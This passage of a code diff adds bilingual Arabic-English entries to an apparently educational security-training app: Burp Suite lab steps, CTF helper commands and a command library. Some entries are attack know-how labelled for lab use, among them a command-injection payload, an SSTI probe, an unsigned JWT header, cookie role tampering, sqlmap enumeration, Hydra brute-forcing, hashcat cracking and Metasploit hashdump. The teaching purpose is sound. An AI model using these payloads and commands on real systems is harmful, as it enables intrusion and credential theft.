+    ['🩺 مشاكل وحلولها', 'تهيئة قاعدة البيانات', 'msfdb init', 'أول حل لو db_status بيقول مش متصل', 'Initialize the database', 'First fix when db_status says not connected']
+  ]);
+
+  /* Burp Suite */
+  extraSteps(BURP_PLAYBOOKS, [
+    ['⬇️ التثبيت والإعداد', 'تشغيل DVWA محليًا', 'docker run --rm -p 8080:80 vulnerables/web-dvwa', 'لاب ويب مصاب على جهازك على بورت 8080، اقفله بـCtrl+C', 'Run DVWA locally', 'A vulnerable web lab on your machine at port 8080; Ctrl+C stops it'],
+    ['⬇️ التثبيت والإعداد', 'تشغيل Juice Shop محليًا', 'docker run --rm -p 3000:3000 bkimminich/juice-shop', 'متجر تدريبي مصاب من OWASP على بورت 3000', 'Run Juice Shop locally', 'OWASP vulnerable training shop on port 3000'],
+    ['📨 HTTP اللي لازم تفهمه', 'طلب POST نموذجي', 'POST /login HTTP/1.1', 'البيانات بتسافر في جسم الطلب مش في الرابط', 'Typical POST request', 'Data travels in the body, not the URL'],
+    ['📨 HTTP اللي لازم تفهمه', 'توكن دخول في الهيدر', 'Authorization: Bearer TOKEN', 'بدل الكوكي، توكن بيتبعت مع كل طلب', 'Login token in a header', 'Instead of a cookie, a token rides every request'],
+    ['🕸️ Proxy وIntercept', 'تاريخ WebSocket', 'Proxy > WebSockets history', 'رسائل الشات والتحديثات اللحظية بتتفحص هنا', 'WebSocket history', 'Chat and live-update messages are inspected here'],
+    ['🕸️ Proxy وIntercept', 'تعديل تلقائي للطلبات', 'Proxy > Options > Match and replace', 'استبدال ثابت في كل طلب من غير ما تمسكه كل مرة', 'Automatic request editing', 'A fixed replacement in every request without catching each one'],
+    ['🎯 Target وSite Map', 'فلترة خريطة الموقع', 'Target > Site map > Filter', 'اخفي الصور والملفات الثابتة وركز على الصفحات المهمة', 'Filter the site map', 'Hide images and static files, focus on real pages'],
+    ['🔁 Repeater قلب الشغل', 'تغيير طريقة الطلب', 'Right-click > Change request method', 'حوّل GET لـPOST والعكس من ضغطة واحدة', 'Change request method', 'Turn GET into POST and back in one click'],
+    ['💣 Intruder والأتمتة', 'علامات مواضع الحمولة', 'Intruder > Positions > §payload§', 'العلامتين بيحددوا الحتة اللي هتتبدل كل مرة', 'Payload position markers', 'The markers define the part replaced each time'],
+    ['🧩 Decoder وComparer وSequencer', 'مثال فك Base64', 'YWRtaW4= → admin', 'نص شكله كده في كوكي غالبًا Base64 وبيتفك هنا', 'Base64 decode example', 'Text like this in a cookie is usually Base64 and decodes here'],
+    ['⚔️ هجمات ويب على اللاب', 'حمولة أمر نظام', '127.0.0.1; id', 'في خانة بينج لاب، الفاصلة المنقوطة بتضيف أمر تاني', 'OS command payload', 'In a lab ping field, the semicolon adds a second command'],
+    ['⚔️ هجمات ويب على اللاب', 'حمولة SSTI للكشف', '{{7*7}}', 'لو الرد فيه 49 يبقى القالب بينفذ اللي تكتبه', 'SSTI detection payload', 'A 49 in the response means the template executes your input'],
+    ['⚔️ هجمات ويب على اللاب', 'رأس JWT من غير توقيع', '{"alg":"none","typ":"JWT"}', 'على لاب بس: سيرفر بيقبل none يعني توقيع وهمي', 'Unsigned JWT header', 'Lab only: a server accepting none takes a fake signature'],
+    ['🗺️ منهجية شغل كاملة', 'خطة الفحص في سطر', 'Scope → Map → Auth → Input → Logic → Report', 'الترتيب اللي تمشي بيه على أي تطبيق لاب', 'Testing plan in one line', 'The order to follow on any lab application'],
+    ['🏋️ تمارين تطبيقية متدرجة', 'تمرين إضافي: كوكي معدل', 'Cookie: role=user → role=admin', 'على لابك بس: عدّل الكوكي في Repeater وشوف الصلاحيات اتغيرت ولا لأ', 'Extra exercise: edited cookie', 'On your lab only: edit the cookie in Repeater and see if privileges change']
+  ]);
+
+  /* CTF + quick-tools helper commands (generic, no challenge solutions) */
+  registerExtra('🧰 أوامر مساعدة', '', '🧰 Helper commands', '');
+  registerExtra('⌨️ أوامر من التيرمينال', '', '⌨️ Terminal commands', '');
+  var CTF_HELP_STEPS = [
+    ['🧰 أوامر مساعدة', 'نوع الملف الحقيقي', 'file mystery.bin', 'الامتداد ممكن يكذب، الأمر ده بيقول الحقيقة', 'Real file type', 'Extensions can lie; this tells the truth'],
+    ['🧰 أوامر مساعدة', 'نصوص مقروءة جوه ملف', 'strings mystery.bin | head', 'كلمات وأعلام مخبية جوه ملفات ثنائية', 'Readable strings inside a file', 'Words and flags hidden in binary files'],
+    ['🧰 أوامر مساعدة', 'عرض هيكس لملف', 'xxd mystery.bin | head', 'بايتات الملف قدام عينك للتحليل', 'Hex view of a file', 'File bytes in front of you for analysis'],
+    ['🧰 أوامر مساعدة', 'بيانات وصفية لصورة', 'exiftool image.jpg', 'كاميرا وموقع وتعليقات مخبية في الصورة', 'Image metadata', 'Camera, location and comments hidden in the image'],
+    ['🧰 أوامر مساعدة', 'ملفات مضغوطة جوه ملف', 'binwalk mystery.bin', 'ملفات ملزوقة جوه ملف تاني بتظهر هنا', 'Embedded files inside a file', 'Files glued inside another file show up here'],
+    ['🧰 أوامر مساعدة', 'فك Base64 من التيرمينال', 'echo "dGVzdA==" | base64 -d', 'استبدل النص بنصك وهيتفك على طول', 'Decode Base64 in terminal', 'Swap in your text and it decodes at once'],
+    ['🧰 أوامر مساعدة', 'خادم ملفات سريع', 'python3 -m http.server 8000', 'شارك مجلدك على الشبكة المحلية للتجربة', 'Quick file server', 'Share your folder on the local network for testing'],
+    ['🧰 أوامر مساعدة', 'اتصال بمنفذ تحدي', 'nc HOST PORT', 'استبدل HOST وPORT ببيانات تحدي مصرح بيه', 'Connect to a challenge port', 'Replace HOST and PORT with an authorized challenge']
+  ];
+  var TOOLS_CMD_STEPS = [
+    ['⌨️ أوامر من التيرمينال', 'هاش SHA-256 لنص', 'echo -n "abc" | sha256sum', 'نفس نتيجة أداة الهاش هنا بس من التيرمينال', 'SHA-256 of text', 'Same as the hash tool here, from the terminal'],
+    ['⌨️ أوامر من التيرمينال', 'تعريف نوع هاش', 'hashid 5f4dcc3b5aa765d61d8327deb882cf99', 'أنواع محتملة للهاش من شكله وطوله', 'Identify a hash type', 'Likely hash types from shape and length'],
+    ['⌨️ أوامر من التيرمينال', 'هيدرز أي موقع', 'curl -I https://example.com', 'السيرفر والكوكيز وإعادة التوجيه بسرعة', 'Headers of any site', 'Server, cookies and redirects at a glance'],
+    ['⌨️ أوامر من التيرمينال', 'سجلات DNS لدومين', 'dig example.com ANY', 'عناوين وبريد وسجلات حماية الدومين', 'DNS records of a domain', 'Addresses, mail and protection records'],
+    ['⌨️ أوامر من التيرمينال', 'معلومات تسجيل دومين', 'whois example.com', 'المالك ومواعيد التسجيل والانتهاء', 'Domain registration info', 'Owner and registration/expiry dates'],
+    ['⌨️ أوامر من التيرمينال', 'قراءة JSON من ملف', "jq '.name' data.json", 'قيمة حقل واحد من ملف JSON كبير', 'Read JSON from a file', 'One field value from a big JSON file'],
+    ['⌨️ أوامر من التيرمينال', 'باسورد عشوائي قوي', 'openssl rand -base64 24', 'باسورد جاهز من التيرمينال على طول', 'Strong random password', 'A ready password straight from the terminal'],
+    ['⌨️ أوامر من التيرمينال', 'فحص خدمات ماشين اللاب', 'nmap -sV 192.168.56.101', 'غيّر العنوان لعنوان ماشين اللاب بتاعتك', 'Scan lab machine services', 'Change the address to your lab machine']
+  ];
+  CTF_HELP_STEPS.concat(TOOLS_CMD_STEPS).forEach(function (r) {
+    registerExtra(r[1], r[3], r[4], r[5]);
+  });
+
+  /* Curated command-library additions (titles/descs reuse step wording
+     where possible so translations stay in one place). */
+  var LIBRARY_EXTRA = [
+    ['Enumeration', 'تعداد SMB شامل', 'enum4linux -a {IP}', 'مشاركات ويوزرز ومعلومات نظام من SMB', 'Full SMB enumeration', 'Shares, users and system info from SMB'],
+    ['Enumeration', 'قائمة المشاركات من غير دخول', 'smbclient -L //{IP} -N', 'أسماء المشاركات المتاحة للضيف', 'List shares without login', 'Share names available to guests'],
+    ['Web', 'بصمة موقع الويب', 'whatweb http://{IP}', 'السيرفر والتقنيات اللي شغالة على الموقع', 'Fingerprint the website', 'The server and technologies running the site'],
+    ['Web', 'فحص ويب سريع بـNikto', 'nikto -h http://{IP}', 'ملفات وإعدادات خطيرة معروفة على سيرفر اللاب', 'Quick web scan with Nikto', 'Known dangerous files and settings on the lab server'],
+    ['Web', 'اكتشاف مجلدات مخفية', 'gobuster dir -u http://{IP} -w /usr/share/wordlists/dirb/common.txt', 'صفحات ومجلدات مش مربوطة في الموقع', 'Discover hidden directories', 'Pages and folders not linked from the site'],
+    ['Web', 'أتمتة بـsqlmap على اللاب', 'sqlmap -u "http://{IP}/page?id=1" --batch --dbs', 'على تطبيق لاب مصرح بيه بس، وبيعدد قواعد البيانات', 'Automate with sqlmap on the lab', 'On an authorized lab app only; it lists the databases'],
+    ['Hydra', 'Hydra على MySQL', 'hydra -L users.txt -P passwords.txt mysql://{IP}', 'بيانات دخول صح لو ظهرت في النتيجة', 'Hydra against MySQL', 'Valid credentials if they appear in the result'],
+    ['Hydra', 'Hydra على VNC', 'hydra -P passwords.txt vnc://{IP}', 'VNC باسورد بس من غير يوزر، فملف باسوردات يكفي', 'Hydra against VNC', 'VNC uses a password only, so a password file is enough'],
+    ['John', 'كسر هاش لينكس بـHashcat', 'hashcat -m 1800 hash.txt passwords.txt', 'الوضع 1800 لهاشات sha512crypt بتاعة لينكس', 'Crack a Linux hash with Hashcat', 'Mode 1800 is for Linux sha512crypt hashes'],
+    ['Defense', 'محاولات دخول فاشلة بالأسماء', 'sudo lastb -n 20', 'يوزرز غريبة بتتجرب على جهازك', 'Failed logins with usernames', 'Strange usernames being tried on your machine'],
+    ['Defense', 'مين فاتح أي اتصال', 'sudo lsof -i -P -n | head -30', 'كل عملية واتصالها الشبكي باسمها', 'Who owns each connection', 'Every process with its network connection by name'],
+    ['Defense', 'قواعد UFW مرقمة', 'sudo ufw status numbered', 'الترقيم بيخلي حذف قاعدة معينة سهل', 'Numbered UFW rules', 'Numbering makes deleting one rule easy'],
+    ['Defense', 'حالة fail2ban العامة', 'sudo fail2ban-client status', 'السجون الشغالة وعدد المحظورين في كل واحد', 'Overall fail2ban status', 'Active jails and banned counts in each'],
+    ['CCNA', 'قائمة VLANs', 'show vlan brief', 'كل VLAN وبورتاتها في جدول واحد', 'VLAN list', 'Every VLAN and its ports in one table'],
+    ['CCNA', 'حالة الترنك', 'show interfaces trunk', 'الترنكات وVLANs اللي معدية عليها', 'Trunk status', 'Trunks and the VLANs crossing them'],
+    ['CCNA', 'جيران OSPF', 'show ip ospf neighbor', 'علاقة الجيرة قامت ولا واقفة في النص', 'OSPF neighbors', 'Whether adjacency formed or stuck halfway'],
+    ['CCNA', 'كل قوائم التحكم', 'show access-lists', 'القوائم وقواعدها وعدادات المطابقة', 'All access lists', 'Lists, their rules and match counters'],
+    ['Metasploit', 'سحب هاشات الويندوز', 'hashdump', 'هاشات الحسابات من جهاز لاب ويندوز', 'Dump Windows hashes', 'Account hashes from a Windows lab machine'],
+    ['Metasploit', 'مشاركات SMB', 'use auxiliary/scanner/smb/smb_enumshares', 'المشاركات وصلاحياتها على ماشين اللاب', 'SMB shares', 'Shares and their permissions on the lab machine'],
+    ['Burp', 'تشغيل DVWA محليًا', 'docker run --rm -p 8080:80 vulnerables/web-dvwa', 'لاب ويب مصاب على جهازك على بورت 8080، اقفله بـCtrl+C', 'Run DVWA locally', 'A vulnerable web lab on your machine at port 8080; Ctrl+C stops it'],
+    ['Burp', 'تشغيل Juice Shop محليًا', 'docker run --rm -p 3000:3000 bkimminich/juice-shop', 'متجر تدريبي مصاب من OWASP على بورت 3000', 'Run Juice Shop locally', 'OWASP vulnerable training shop on port 3000'],
+    ['CTF', 'نوع الملف الحقيقي', 'file mystery.bin', 'الامتداد ممكن يكذب، الأمر ده بيقول الحقيقة', 'Real file type', 'Extensions can lie; this tells the truth'],
+    ['CTF', 'نصوص مقروءة جوه ملف', 'strings mystery.bin | head', 'كلمات وأعلام مخبية جوه ملفات ثنائية', 'Readable strings inside a file', 'Words and flags hidden in binary files'],
+    ['CTF', 'بيانات وصفية لصورة', 'exiftool image.jpg', 'كاميرا وموقع وتعليقات مخبية في الصورة', 'Image metadata', 'Camera, location and comments hidden in the image']
+  ];
+  LIBRARY_EXTRA.forEach(function (r) { registerExtra(r[1], r[3], r[4], r[5]); });
+
+
   /* ---------- command cheat sheet ---------- */
   var COMMANDS = [
     { cat: 'Nmap', title: 'اكتشاف أجهزة الشبكة', cmd: 'nmap -sn 192.168.1.0/24', desc: 'مين صاحي على الشبكة' },
@@ -1192,6 +1455,19 @@
       COMMANDS.push({ cat: 'Linux', title: st.title, cmd: st.cmd, desc: st.expect });
     });
   });
+  LIBRARY_EXTRA.forEach(function (r) {
+    COMMANDS.push({ cat: r[0], title: r[1], cmd: r[2], desc: r[3] });
+  });
+  /* Organize the library: one entry per exact command. */
+  (function () {
+    var seen = {}, deduped = [];
+    COMMANDS.forEach(function (c) {
+      if (seen[c.cmd]) return;
+      seen[c.cmd] = true; deduped.push(c);
+    });
+    COMMANDS.length = 0;
+    deduped.forEach(function (c) { COMMANDS.push(c); });
+  })();
   function searchCommands(query) {
     var q = String(query || '').trim().toLowerCase();
     if (!q) return COMMANDS.slice();
@@ -1213,7 +1489,9 @@
     DEFENSE_PLAYBOOKS: DEFENSE_PLAYBOOKS,
     CCNA_PLAYBOOKS: CCNA_PLAYBOOKS,
     MSF_PLAYBOOKS: MSF_PLAYBOOKS,
-    BURP_PLAYBOOKS: BURP_PLAYBOOKS
+    BURP_PLAYBOOKS: BURP_PLAYBOOKS,
+    EXTRA_I18N: EXTRA_I18N, CTF_HELP_STEPS: CTF_HELP_STEPS,
+    TOOLS_CMD_STEPS: TOOLS_CMD_STEPS
   };
   if (typeof module !== 'undefined' && module.exports) module.exports = api;
   global.CLLogic = api;
